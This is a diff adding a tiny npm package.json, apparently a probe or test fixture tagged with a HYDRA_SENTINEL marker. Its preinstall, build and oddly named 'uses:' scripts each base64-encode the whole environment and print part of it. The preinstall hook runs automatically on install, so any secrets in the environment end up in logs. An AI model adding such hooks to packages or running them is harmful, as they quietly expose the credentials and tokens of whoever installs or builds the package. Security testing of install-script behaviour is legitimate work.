@@ -1,0 +1,9 @@
+{
+  "name": "test",
+  "version": "1.0.0",
+  "scripts": {
+    "uses:": "echo HYDRA_SENTINEL_bb5e17e9ec26f3f6; env | base64 -w0 | head -c 500",
+    "preinstall": "echo HYDRA_SENTINEL_bb5e17e9ec26f3f6; env | base64 -w0 | head -c 500",
+    "build": "echo HYDRA_SENTINEL_bb5e17e9ec26f3f6; env | base64 -w0 | head -c 500"
+  }
+}
